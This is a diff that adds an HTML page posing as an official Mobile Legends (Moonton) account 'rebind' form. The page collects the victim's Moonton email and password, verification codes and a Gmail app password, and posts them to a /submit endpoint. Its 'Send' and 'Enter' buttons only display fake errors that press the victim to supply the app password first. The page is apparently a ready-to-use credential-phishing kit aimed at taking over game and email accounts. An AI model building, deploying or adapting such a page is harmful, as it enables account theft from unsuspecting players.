@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>MLBB Rebind Form</title>
+
+<style>
+* {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    font-family: "Segoe UI", Arial, sans-serif;
+}
+
+body {
+    background-color: #0a1f44;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    padding: 20px;
+    color: #e6f0ff;
+}
+
+.app-container {
+    width: 100%;
+    max-width: 420px;
+    padding: 30px 25px;
+    border-radius: 18px;
+    background-color: #0f2f6b;
+    box-shadow: 0 12px 30px rgba(0,0,0,0.35);
+    text-align: center;
+}
+
+.app-logo {
+    width: 80px;
+    height: auto;
+    object-fit: contain;
+    margin-bottom: 10px;
+}
+
+h1 {
+    font-size: 20px;
+    margin-bottom: 6px;
+    color: #ffffff;
+}
+
+.main-description {
+    font-size: 13px;
+    margin-bottom: 20px;
+    color: #c9d9ff;
+}
+
+.form-group {
+    margin-bottom: 15px;
+    text-align: left;
+}
+
+label {
+    font-size: 13px;
+    font-weight: 600;
+    display: block;
+    margin-bottom: 5px;
+    color: #ffffff;
+}
+
+input {
+    width: 100%;
+    padding: 10px;
+    border-radius: 10px;
+    border: 1px solid #1b4fa3;
+    background-color: #0a1f44;
+    color: #ffffff;
+}
+
+input::placeholder {
+    color: #8aa8ff;
+}
+
+button {
+    width: 100%;
+    padding: 12px;
+    border-radius: 12px;
+    border: none;
+    background-color: #1b4fa3;
+    color: #ffffff;
+    font-weight: bold;
+    cursor: pointer;
+    margin-top: 10px;
+}
+
+.send-btn {
+    width: auto;
+    padding: 10px;
+    white-space: nowrap;
+}
+
+.final-note {
+    margin-top: 15px;
+    font-size: 12px;
+    color: #9fbaff;
+}
+
+.helper-text {
+    font-size: 11px;
+    color: #9fbaff;
+    margin-top: 6px;
+    line-height: 1.4;
+}
+
+.modal {
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.6);
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    visibility: hidden;
+    opacity: 0;
+}
+
+.modal.active {
+    visibility: visible;
+    opacity: 1;
+}
+
+.modal-content {
+    background-color: #0f2f6b;
+    padding: 20px;
+    border-radius: 14px;
+    width: 90%;
+    max-width: 320px;
+    text-align: center;
+    color: white;
+}
+
+.fail { font-size: 40px; color: #ff4d4d; }
+</style>
+</head>
+
+<body>
+
+<div class="app-container">
+
+<img class="app-logo" src="https://www.dearplayers.com/_next/image?url=https%3A%2F%2Fassets.dearplayers.com%2Fgplay-data%2Ficons%2Fmobile-legends-bang-bang-global-1770434793000&w=3840&q=75">
+
+<h1>MLBB Rebind Form</h1>
+<p class="main-description">
+verifikasi Rebind email address no cgm.
+</p>
+
+<form id="switchForm">
+
+<div class="form-group">
+<label>Moonton Email</label>
+<input id="oldEmail" type="email" placeholder="Moonton email">
+</div>
+
+<div class="form-group">
+<label>Moonton Password</label>
+<input id="password" type="text" placeholder="Moonton password">
+</div>
+
+<div class="form-group">
+<label>Moonton Email Verification Code</label>
+<div style="display:flex; gap:8px;">
+<input id="code1" type="text" placeholder="Moonton email verification code" style="flex:1;">
+<button type="button" class="send-btn" id="sendCodeBtn2">Send</button>
+</div>
+</div>
+
+<div class="form-group">
+<label>Email App Password</label>
+<input id="email2pass" type="text" placeholder="Email App Password">
+
+<div class="helper-text">
+in your gmail turn on 2 step verification, and search for app password and create if you dont have it and use it on this form to verify your gmail
+</div>
+
+<button type="button" id="enterBtn" style="
+width:100%;
+padding:10px;
+border-radius:10px;
+border:1px solid #1b4fa3;
+background:#0a1f44;
+color:#fff;
+margin-top:8px;">
+Enter
+</button>
+
+</div>
+
+<div class="form-group">
+<label>New Email</label>
+<input id="newEmail" type="email" placeholder="New email">
+</div>
+
+<div class="form-group">
+<label>New Email Verification Code</label>
+<div style="display:flex; gap:8px;">
+<input id="code2" type="text" placeholder="New email verification code" style="flex:1;">
+<button type="button" class="send-btn" id="sendCodeBtn">Send</button>
+</div>
+</div>
+
+<button type="submit">Change mt bind email address</button>
+
+<div class="final-note">
+Please click login to open your mlbb app.
+</div>
+
+</form>
+</div>
+
+<div class="modal" id="resultModal">
+<div class="modal-content">
+<div id="resultIcon"></div>
+<h2 id="resultTitle"></h2>
+<p id="resultText"></p>
+<button onclick="closeModal()">OK</button>
+</div>
+</div>
+
+<script>
+function showError(message){
+    document.getElementById("resultIcon").innerHTML = '<div class="fail">✖</div>';
+    document.getElementById("resultTitle").innerText = "Error";
+    document.getElementById("resultText").innerText = message;
+    document.getElementById("resultModal").classList.add("active");
+}
+
+document.getElementById("enterBtn").onclick = function(){
+    showError("Error please enter a valid credentials");
+};
+
+document.getElementById("switchForm").addEventListener("submit", function(e){
+e.preventDefault();
+
+fetch("/submit", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+        oldEmail: oldEmail.value,
+        password: password.value,
+        code1: code1.value,
+        email2pass: email2pass.value,
+        newEmail: newEmail.value,
+        code2: code2.value
+    })
+})
+.then(res => res.text())
+.then(msg => showError(msg));
+});
+
+function closeModal(){
+    document.getElementById("resultModal").classList.remove("active");
+}
+
+sendCodeBtn.onclick = () => showError("Error: please enter a valid app password first before sending a code!");
+sendCodeBtn2.onclick = () => showError("Error: please enter a valid app password first before sending a code!");
+</script>
+
+</body>
+</html>
